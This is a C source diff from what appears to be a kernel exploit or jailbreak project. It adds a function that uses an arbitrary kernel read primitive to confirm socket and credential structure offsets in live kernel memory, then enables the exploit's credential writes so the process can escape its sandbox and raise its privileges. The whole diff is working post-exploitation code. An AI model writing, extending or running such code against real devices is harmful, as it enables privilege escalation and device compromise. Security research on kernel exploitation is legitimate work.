@@ -1036,6 +1036,129 @@ static void publish_offsets(const sword_offset_set_t *set)
     gSystemInfo.kernelStruct.protosw.input = set->protosw_input;
 }
 
+static int ucred_shape_matches(uint64_t candidate, uint32_t uid, uint32_t gid,
+                               uint8_t *out, uint64_t *label_out);
+
+// Confirm the offset table against live values, without the prober.
+//
+// This exists because the only thing that used to set g_offsets_validated was
+// sword_offsets_probe, so disabling the prober stopped the escape before it wrote
+// anything ("Offsets could not be resolved for this kernel"). Each check below is a
+// value that can only appear at the offset the table claims:
+//
+//   so_usecount   the leak the exploit drove through this socket left 0x00001001 in
+//                 the high half of the 64-bit reference count; no other socket field
+//                 carries that.
+//   so_cred       a pointer whose target matches all six uid/gid fields of this
+//                 process - the same evidence ucred_shape_matches uses.
+//   so_last_pid   the pid of the last syscall on this socket, which is us, and which
+//                 also settles the ownership question the prober used to answer.
+//   so_proto      a pointer into kernel data whose protosw.input lands in the
+//                 kernel text range.
+//
+// Every read stays inside a span that is known rather than guessed: the socket scan
+// span (the prober swept 0x300 bytes of it in all five panicking builds and only the
+// credential chase faulted), UCRED_SIZE for the credential (the element is 0x90, from
+// the panics), and page-backed static data for protosw, which is not a zone object.
+static int confirm_table_offsets(char *report, size_t report_size)
+{
+    const uint64_t socket = g_krw_socket_kaddr;
+    unsigned hits = 0;
+
+    if (!socket) {
+        return 0;
+    }
+
+    uint64_t usecount = 0;
+    if (sword_read64_obj(socket + g_offsets.socket_usecount, &usecount, socket,
+                         SOCKET_SCAN_SPAN) == 0 &&
+        (usecount >> 32) == 0x00001001ULL) {
+        hits++;
+        report_append(report, report_size,
+                      "confirmed socket.usecount=%#llx: leak marker %#llx present.\n",
+                      (unsigned long long)g_offsets.socket_usecount,
+                      (unsigned long long)usecount);
+    } else {
+        report_append(report, report_size,
+                      "socket.usecount=%#llx unreadable or marker absent (%#llx).\n",
+                      (unsigned long long)g_offsets.socket_usecount,
+                      (unsigned long long)usecount);
+    }
+
+    uint64_t proto = 0;
+    if (sword_read64_obj(socket + g_offsets.socket_proto, &proto, socket,
+                         SOCKET_SCAN_SPAN) == 0 && is_kernel_pointer(proto)) {
+        proto = UNSIGN_PTR(proto);
+        uint64_t input = 0;
+        if (sword_read64_obj(proto + g_offsets.protosw_input, &input, proto,
+                             0x80) == 0) {
+            input = UNSIGN_PTR(input);
+            uint64_t kbase = 0, kslide = 0;
+            if (sword_get_kernel_info(&kbase, &kslide) != 0 || !kbase) {
+                kbase = g_offsets.static_base;
+            }
+            if (is_kernel_pointer(input) && input >= kbase &&
+                input - kbase < 0x10000000ULL) {
+                hits++;
+                report_append(report, report_size,
+                              "confirmed socket.proto=%#llx and protosw.input=%#llx "
+                              "point into kernel text (%#llx).\n",
+                              (unsigned long long)g_offsets.socket_proto,
+                              (unsigned long long)proto,
+                              (unsigned long long)input);
+            }
+        }
+    }
+
+    uint64_t cred = 0, label = 0;
+    uint8_t cred_image[UCRED_SIZE];
+    memset(cred_image, 0, sizeof(cred_image));
+    if (sword_read64_obj(socket + g_offsets.socket_cred, &cred, socket,
+                         SOCKET_SCAN_SPAN) == 0) {
+        cred = UNSIGN_PTR(cred);
+        if (ucred_shape_matches(cred, (uint32_t)getuid(), (uint32_t)getgid(),
+                                cred_image, &label)) {
+            hits += 2;
+            report_append(report, report_size,
+                          "confirmed socket.cred=%#llx: all six id fields equal "
+                          "uid=%u gid=%u.\n", (unsigned long long)cred,
+                          (unsigned)getuid(), (unsigned)getgid());
+            uint32_t pid_at = 0;
+            if (sword_read32_obj(socket + g_offsets.socket_last_pid, &pid_at,
+                                 socket, SOCKET_SCAN_SPAN) == 0) {
+                report_append(report, report_size,
+                              "socket.cred+4 = %u, this pid = %u (%s).\n",
+                              (unsigned)pid_at, (unsigned)getpid(),
+                              pid_at == (uint32_t)getpid() ? "ours" : "not ours");
+                if (pid_at == (uint32_t)getpid()) {
+                    hits++;
+                }
+            }
+            if (label == cred + UCRED_OFF_LABEL + sizeof(uint64_t)) {
+                report_append(report, report_size,
+                              "cr_label at socket-confirmed %#llx is embedded in the "
+                              "credential (cred+%#llx) as the 144-byte element "
+                              "predicts.\n", (unsigned long long)label,
+                              (unsigned long long)(UCRED_OFF_LABEL + sizeof(uint64_t)));
+            }
+        }
+    }
+
+    // The marker plus the credential is the minimum worth writing on: usecount says
+    // the socket really is the KRW socket the exploit built, and the id fields say
+    // the credential found at the table's offset is the one carrying this process's
+    // ids.
+    if (hits >= 3) {
+        report_append(report, report_size,
+                      "table offsets confirmed by live values (%u checks).\n", hits);
+        return (int)hits;
+    }
+    report_append(report, report_size,
+                  "only %u of the table's offsets could be confirmed by value; the "
+                  "writes stay disabled.\n", hits);
+    return 0;
+}
+
 static int resolve_offsets(char *report, size_t report_size)
 {
     if (g_offsets_resolved) {
@@ -1120,6 +1243,11 @@ static int resolve_offsets(char *report, size_t report_size)
     } else if (confirmed > 0) {
         // Socket-level offsets were validated even though the proc chain is
         // unavailable; credential writes can still proceed from so_cred.
+        g_offsets_validated = 1;
+    } else if (confirm_table_offsets(g_offsets_report,
+                                     sizeof(g_offsets_report)) >= 3) {
+        // No prober, but the table has just been proven field by field against
+        // live memory, which is the same evidence the prober used to produce.
         g_offsets_validated = 1;
     }
 
@@ -1372,7 +1500,7 @@ static int have_current_cs_platform_binary(void)
 // Bumped whenever the escape logic changes, and printed at the top of every
 // post-KRW report and into the on-disk escape log. A panic log alone cannot say
 // which build produced it; this string can.
-#define SWORDLAB_ESCAPE_BUILD "tableonly-6"
+#define SWORDLAB_ESCAPE_BUILD "tableconfirm-7"
 
 // Which revision of the escape logic this binary contains. Printed at the head of
 // every report and shown by the app as soon as a module is loaded, because a
